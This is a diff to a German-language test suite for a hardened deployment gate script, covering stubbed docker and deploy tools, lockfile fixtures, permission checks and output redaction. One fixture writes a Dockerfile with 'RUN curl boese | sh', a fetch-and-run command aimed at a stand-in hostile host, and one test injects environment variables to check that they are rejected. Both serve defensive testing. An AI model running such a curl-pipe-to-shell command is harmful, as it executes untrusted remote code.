@@ -58,7 +58,7 @@ case "$1" in
   run) f run_fehler && exit 1; printf '%s\n' "$*" >"$z/run.log" ;;
   logs) f nie_bereit || echo "CENTRIC läuft auf Port 3000" ;;
   exec) cat >/dev/null; f smoke_fehler && exit 1; echo SMOKE OK ;;
-  inspect) case "$*" in *RestartCount*) echo "true 0" ;; *) echo true ;; esac ;;
+  inspect) case "$*" in *'{{.Image}}'*) cat "$z/laeuft" 2>/dev/null ;; *RestartCount*) echo "true 0" ;; *) echo true ;; esac ;;
   rm) ;;
   *) exit 1 ;;
 esac
@@ -66,13 +66,16 @@ esac
 const SCHALTER = bash(String.raw`#!/bin/bash
 z="@STUB@"
 { printf 'ARGS %s\n' "$*"; env | LC_ALL=C sort | sed 's/^/ENV /'; } >>"$z/schalter.log"
-[[ -f "$z/schalter_code" ]] && exit "$(cat "$z/schalter_code")"
-exit 0
+[[ -f "$z/signal" ]] && { kill -TERM $PPID; kill -HUP $PPID; kill -INT $PPID; sleep 0.3; }
+c=0; [[ -f "$z/schalter_code" ]] && c="$(cat "$z/schalter_code")"
+[[ "$c" == 0 || "$c" == 3 ]] && printf '%s' "$CENTRIC_BILD_ID" >"$z/laeuft"
+exit "$c"
 `);
 
+const schalterPfad = () => path.join(tor, "schalter/vps-deploy.sh");
 function konfig(extra = {}) {
   const k = {
-    DOCKER: path.join(stub, "docker"), SSH_KEYGEN, SCHALTER: path.join(stub, "schalter"),
+    DOCKER: path.join(stub, "docker"), SSH_KEYGEN, SCHALTER: schalterPfad(),
     EINGANG: eingang, ZUSTAND: zustand, VERZ: path.join(t, "app"), SICHERUNG_VERZ: path.join(t, "sich"),
     SICHERUNG_KONFIG: path.join(t, "sich/env"), FREIGABEN: path.join(t, "app/FREIGEGEBENE-IMAGES.md"),
     ANWENDUNG_URL: "https://app.example.test", KONTAKT_MAIL: "info@example.test", PRUEFER: "ssh", SCHLUESSELART: "ssh-ed25519", ...extra,
@@ -94,16 +97,22 @@ function erlaube(...namen) {
 function lauf(aktion, ...rest) {
   const args = aktion === undefined ? [] : [aktion, ...rest];
   const r = spawnSync(path.join(tor, "tor.sh"), args, { encoding: "utf8", timeout: 60_000, env: { ...process.env, ...(lauf.env || {}) } });
+  if (process.env.TOR_DEBUG) console.log("TORAUS", r.stdout + r.stderr);
   return { code: r.status, aus: r.stdout + r.stderr };
 }
 
 let quelleSumme = {};
-function quelle(commit, inhalt = "x") {
+const LOCK = (aufloesung = "https://registry.npmjs.org/a/-/a-1.0.0.tgz") => JSON.stringify({ lockfileVersion: 3, packages: {
+  "": { name: "x", dependencies: { a: "^1.0.0" } },
+  "node_modules/a": { version: "1.0.0", resolved: aufloesung, integrity: "sha512-abc" } } });
+function quelle(commit, inhalt = "x", { lock = LOCK(), pkg = '{"dependencies":{"a":"^1.0.0"}}' } = {}) {
   const d = path.join(t, "q-" + commit.slice(0, 4));
   schreibe(path.join(d, "server.mjs"), `// ${inhalt}\n`);
   schreibe(path.join(d, "Dockerfile"), "FROM boese\nRUN curl boese | sh\n");
+  schreibe(path.join(d, "package.json"), pkg);
+  schreibe(path.join(d, "package-lock.json"), lock);
   const a = path.join(t, `quelle-${commit.slice(0, 4)}.tar`);
-  execFileSync("tar", ["-cf", a, "-C", d, "server.mjs", "Dockerfile"]);
+  execFileSync("tar", ["-cf", a, "-C", d, "server.mjs", "Dockerfile", "package.json", "package-lock.json"]);
   quelleSumme[commit] = sha(readFileSync(a));
   return a;
 }
@@ -145,7 +154,14 @@ beforeEach(() => {
   rmSync(path.join(tor, "tor.conf.beispiel")); rmSync(path.join(tor, "sudoers.beispiel"));
   mkdirSync(eingang, { mode: 0o755 }); mkdirSync(zustand, { mode: 0o700 }); mkdirSync(stub);
   schreibe(path.join(stub, "docker"), DOCKER.replace("@STUB@", stub), 0o755);
-  schreibe(path.join(stub, "schalter"), SCHALTER.replace("@STUB@", stub), 0o755);
+  schreibe(schalterPfad(), SCHALTER.replace("@STUB@", stub), 0o755);
+  const app = path.join(t, "app");
+  schreibe(path.join(app, ".env"), "CENTRIC_PFEFFER=x\n", 0o600);
+  schreibe(path.join(app, "compose.override.yml"), "services:\n  centric-dp-web:\n    image: centric-dp:aaaaaaaa\n");
+  schreibe(path.join(app, "FREIGEGEBENE-IMAGES.md"), "# Sperren\n");
+  mkdirSync(path.join(app, "data")); mkdirSync(path.join(app, "zustand"));
+  schreibe(path.join(t, "sich/env"), "CENTRIC_PROD_IMAGE=x\n", 0o600);
+  schreibe(path.join(t, "sich/sicherung-ausser-haus.sh"), "exit 0\n", 0o755);
   schreibe(path.join(tor, "sperrliste"), "# leer\n");
   schreibe(path.join(tor, "schluessel-sperre"), "");
   erlaube("betreiber", "ersatz");
@@ -172,7 +188,7 @@ describe.skipIf(!LINUX)("Aufruf und Umgebung", () => {
     lauf.env = { DOCKER: "/bin/false", PATH: "/nirgends", BASH_ENV: "/nirgends/x" };
     const r = lauf("status");
     expect(r.code).toBe(0);
-    expect(r.aus).toBe("TOR status OK status nummer=0 kandidat=keiner kandidat-status=- aktiv=keiner sperren=0\n");
+    expect(r.aus).toBe("TOR status OK status nummer=0 kandidat=keiner kandidat-status=- aktiv=keiner sperren=0 unterbrochen=nein\n");
   });
   it("eingeschmuggelte Variable trotz Saubermarke ⇒ 4", () => {
     lauf.env = { TOR_SAUBER: "1", ZUSTAND: "/tmp" };
@@ -189,7 +205,7 @@ describe.skipIf(!LINUX)("Aufruf und Umgebung", () => {
     ["Tor-Verzeichnis für andere schreibbar", () => chmodSync(tor, 0o777)],
     ["Dockerfile des Tors für andere schreibbar", () => chmodSync(path.join(tor, "Dockerfile"), 0o664)],
     ["Dockerfile des Tors fehlt", () => rmSync(path.join(tor, "Dockerfile"))],
-    ["Werkzeug für andere schreibbar", () => chmodSync(path.join(stub, "schalter"), 0o777)],
+    ["Werkzeug für andere schreibbar", () => chmodSync(schalterPfad(), 0o777)],
     ["Zustand für andere schreibbar", () => chmodSync(zustand, 0o777)],
     ["Sperrliste fehlt", () => rmSync(path.join(tor, "sperrliste"))],
     ["Sperrliste mit unbekannter Zeile", () => schreibe(path.join(tor, "sperrliste"), "commit 123\n")],
@@ -457,7 +473,7 @@ describe.skipIf(!LINUX)("ausliefern (Stufe C): signierte Sammelfreigabe", () => 
   });
   it("Ausgabe und Protokoll enthalten keine Werkzeugausgaben", () => {
     abgenommen(C1);
-    schreibe(path.join(stub, "schalter"), `#!/bin/bash\necho GEHEIMWERT-aus-dem-schalter; exit 1\n`, 0o755);
+    schreibe(schalterPfad(), `#!/bin/bash\necho GEHEIMWERT-aus-dem-schalter; exit 1\n`, 0o755);
     signiere(manifest());
     const r = lauf("ausliefern");
     expect(r.aus + protokoll()).not.toContain("GEHEIMWERT");
